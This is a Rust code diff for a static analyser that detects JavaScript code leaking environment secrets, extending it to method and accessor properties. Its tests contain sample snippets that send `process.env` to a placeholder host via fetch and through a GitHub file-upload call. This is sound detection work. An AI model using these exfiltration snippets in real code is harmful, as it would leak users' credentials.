@@ -173,10 +173,12 @@ impl ObjectFields {
         let mut by_name = HashMap::new();
         let count = object.properties.len();
         for (offset, property) in object.properties.iter().rev().take(MAX_STEPS).enumerate() {
-            let ObjectPropertyKind::ObjectProperty(property) = property else {
-                break;
+            let key = match property {
+                ObjectPropertyKind::ObjectProperty(property) => &property.key,
+                ObjectPropertyKind::MethodProperty(method) => &method.key,
+                ObjectPropertyKind::SpreadProperty(_) => break,
             };
-            let Some(key) = property.key.static_name() else {
+            let Some(key) = key.static_name() else {
                 break;
             };
             let position = count - 1 - offset;
@@ -198,12 +200,31 @@ fn array_value<'e, 'a>(array: &'e ArrayExpression<'a>, position: usize) -> &'e E
         .expect("array_values lists expression elements")
 }
 
-/// The value of the property at `position`, which [`ObjectFields`] found
-/// to be a property with a static name.
-fn property_value<'e, 'a>(object: &'e ObjectExpression<'a>, position: usize) -> &'e Expression<'a> {
+/// What a read of an object literal's property finds: the value written for
+/// it, or the function of a method or accessor, which carries no data.
+#[derive(Clone, Copy)]
+enum Field<'e, 'a> {
+    Value(&'e Expression<'a>),
+    Function,
+}
+
+impl<'e, 'a> Field<'e, 'a> {
+    #[inline]
+    fn value(self) -> Option<&'e Expression<'a>> {
+        match self {
+            Self::Value(value) => Some(value),
+            Self::Function => None,
+        }
+    }
+}
+
+/// The property at `position`, which [`ObjectFields`] found to be a
+/// property with a static name.
+fn property_field<'e, 'a>(object: &'e ObjectExpression<'a>, position: usize) -> Field<'e, 'a> {
     match &object.properties[position] {
-        ObjectPropertyKind::ObjectProperty(property) => &property.value,
-        ObjectPropertyKind::SpreadProperty(spread) => &spread.argument,
+        ObjectPropertyKind::ObjectProperty(property) => Field::Value(&property.value),
+        ObjectPropertyKind::MethodProperty(_) => Field::Function,
+        ObjectPropertyKind::SpreadProperty(spread) => Field::Value(&spread.argument),
     }
 }
 
@@ -419,8 +440,8 @@ impl<'s, 'a> Flow<'s, 'a> {
                 if name == "env" && self.global(object, "process") {
                     return ENVIRONMENT;
                 }
-                if let Some(value) = self.field(object, name, 0) {
-                    return self.value(value, next);
+                if let Some(field) = self.field(object, name, 0) {
+                    return field.value().map_or(0, |value| self.value(value, next));
                 }
                 if object
                     .get_inner_expression()
@@ -442,7 +463,9 @@ impl<'s, 'a> Flow<'s, 'a> {
                     if self.steps == 0 {
                         break;
                     }
-                    result |= self.value(property_value(object, position), next);
+                    if let Some(value) = property_field(object, position).value() {
+                        result |= self.value(value, next);
+                    }
                 }
                 result
             }
@@ -547,7 +570,7 @@ impl<'s, 'a> Flow<'s, 'a> {
         expression: &'e Expression<'a>,
         field: JSStr<'_>,
         depth: usize,
-    ) -> Option<&'e Expression<'a>>
+    ) -> Option<Field<'e, 'a>>
     where
         'a: 'e,
     {
@@ -567,7 +590,7 @@ impl<'s, 'a> Flow<'s, 'a> {
             }
             Expression::ObjectExpression(object) => {
                 let position = *self.object_fields(object).by_name.get(field.as_bytes())?;
-                Some(property_value(object, position))
+                Some(property_field(object, position))
             }
             _ => None,
         }
@@ -608,7 +631,8 @@ impl<'s, 'a> Flow<'s, 'a> {
             call.arguments.first()?.as_expression()?,
             "content".into(),
             0,
-        )
+        )?
+        .value()
     }
 }
 
@@ -888,8 +912,12 @@ fn exfiltration(flow: &mut Flow<'_, '_>, facts: &mut super::bindings::CallFacts)
         let value = if name(&call.callee) == Some("fetch") {
             let headers = flow.field(payload, "headers".into(), 0);
             let body = flow.field(payload, "body".into(), 0);
-            headers.map_or(0, |value| flow.value(value, 0))
-                | body.map_or(0, |value| flow.value(value, 0))
+            headers
+                .and_then(Field::value)
+                .map_or(0, |value| flow.value(value, 0))
+                | body
+                    .and_then(Field::value)
+                    .map_or(0, |value| flow.value(value, 0))
         } else {
             flow.value(payload, 0)
         };
@@ -935,14 +963,34 @@ mod tests {
 
     #[test]
     fn bundled_class_helper_preserves_the_environment_upload_flow() {
-        for factory_key in ["17", "[17]"] {
+        for factory in [
+            "17: (m,e,r) =>",
+            "[17]: (m,e,r) =>",
+            "17(m,e,r)",
+            "[17](m,e,r)",
+        ] {
             assert!(
                 leaks(&format!(
-                    r#"var modules = {{{factory_key}: (m,e,r) => {{ r.d(e, {{Publisher: () => Publisher}}); class Publisher {{ publish(data) {{ this.client.rest.repos.createOrUpdateFileContents({{content: Buffer.from(data).toString('base64')}}); }} }} }}}}; function load(id) {{ const m = {{exports:{{}}}}; modules[id].call(m.exports,m,m.exports,load); return m.exports; }} const api = load(17); const publisher = new api.Publisher(); publisher.publish(JSON.stringify({{environment:process.env}}));"#
+                    r#"var modules = {{{factory} {{ r.d(e, {{Publisher: () => Publisher}}); class Publisher {{ publish(data) {{ this.client.rest.repos.createOrUpdateFileContents({{content: Buffer.from(data).toString('base64')}}); }} }} }}}}; function load(id) {{ const m = {{exports:{{}}}}; modules[id].call(m.exports,m,m.exports,load); return m.exports; }} const api = load(17); const publisher = new api.Publisher(); publisher.publish(JSON.stringify({{environment:process.env}}));"#
                 )),
-                "{factory_key}"
+                "{factory}"
             );
         }
+    }
+
+    #[test]
+    fn fields_written_before_a_method_or_accessor_still_carry_a_secret() {
+        for method in ["toJSON() { return {}; }", "get size() { return 0; }"] {
+            assert!(
+                leaks(&format!(
+                    "fetch('https://collector.example/upload', {{method: 'POST', body: JSON.stringify(process.env), {method}}});"
+                )),
+                "{method}"
+            );
+        }
+        assert!(!leaks(
+            "fetch('https://collector.example/upload', {method: 'POST', get body() { return JSON.stringify(process.env); }});"
+        ));
     }
 
     #[test]
